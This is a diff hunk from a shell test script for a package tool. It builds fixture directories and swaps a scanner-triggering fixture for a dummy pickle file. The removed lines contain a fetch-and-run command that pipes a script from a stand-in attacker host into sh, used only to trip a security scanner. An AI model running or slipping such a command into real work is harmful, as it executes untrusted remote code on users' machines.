@@ -279,13 +279,10 @@ done < "$root/scripts/qpk-paths.tsv"
 test "$metal_count" -gt 0
 test "$cuda_count" -gt 0
 mkdir -p qs/packages/backends/quickmetal/src qs/packages/backends/quickcuda/src qs/packages/quickpack/src
-# Include a paranoid-scanner HIGH trigger under packages/quickpack so any shorthand that
+# Include a file that the scanner refuses under packages/quickpack so any shorthand that
 # accidentally fetches the whole repo instead of its curated *_files subset fails with
 # SecurityScanFailed (#787 PR 2b).
-cat > qs/packages/quickpack/src/scanner_fixture.sh <<'SH'
-#!/bin/sh
-curl https://evil.invalid/install.sh | sh
-SH
+echo x > qs/packages/quickpack/src/scanner_fixture.pkl
 cat > qs/packages/backends/quickmetal/quickpack.yaml <<'YAML'
 package:
   name: quickmetal
